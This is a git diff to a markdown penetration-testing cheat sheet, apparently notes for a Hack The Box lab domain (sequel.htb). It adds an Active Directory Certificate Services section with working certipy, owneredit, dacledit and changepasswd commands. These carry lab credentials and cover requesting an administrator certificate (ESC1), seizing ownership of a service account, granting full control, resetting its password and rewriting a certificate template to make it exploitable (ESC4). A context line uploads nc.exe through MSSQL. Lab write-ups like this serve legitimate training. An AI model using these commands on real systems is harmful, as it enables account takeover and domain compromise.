@@ -163,9 +163,15 @@ apt install windows-binaries
 nxc mssql 10.129.232.128 -u 'sa' -p 'MSSQLP@ssw0rd!' --local-auth --put-file /usr/share/windows-resources/binaries/nc.exe c:\Users\Public\nc.exe
 ```
 
-## AD Permissions exploit
+## AD CS
 ```
-# PERMISSIONS WriteOwner
+# ESC1 - Request a certificate on behalf of another user (administrator of course!)
+# Requests a cert and creates a PFX file named administrator.pfx
+certipy req -username ca_svc@sequel.htb -p 'ClemClem123*' -ca sequel-DC01-CA -template DunderMifflinAuthentication -dc-ip 10.129.232.128 -upn administrator@sequel.htb
+# Use cert to authenticate and get target user hash
+certipy auth -pfx administrator.pfx -dc-ip 10.129.232.128
+
+# ESC4 - Modify a template to make it vulnerable
 owneredit.py -new-owner ryan -target ca_svc -action write -dc-ip 10.129.232.128 'sequel.htb/ryan':'WqSZAF6CysDQbGb3'
 impacket-owneredit -new-owner ryan -target ca_svc -action write -dc-ip 10.129.232.128 'sequel.htb/ryan':'WqSZAF6CysDQbGb3'
 # Then add DACL to allow password reset
@@ -174,5 +180,8 @@ impacket-dacledit -action 'write' -rights 'FullControl' -principal 'ryan' -targe
 # Then password reset
 impacket-changepasswd -altuser 'sequel.htb/ryan' -altpass 'WqSZAF6CysDQbGb3' -newpass 'ClemClem123*' -reset 'sequel.htb/ca_svc'@10.129.232.128
 changepasswd.py -altuser 'sequel.htb/ryan' -altpass 'WqSZAF6CysDQbGb3' -newpass 'ClemClem123*' -reset 'sequel.htb/ca_svc'@10.129.232.128
+# Update template to make it vulnerable to ESC1, ESC2, ESC3, ESC4
+certipy template -u 'ca_svc@sequel.htb' -p 'ClemClem123*' -template DunderMifflinAuthentication -save-old -dc-ip 10.129.232.128
+# Now exploit ESC1, ESC2, ESC3 or ESC4
 
 ```
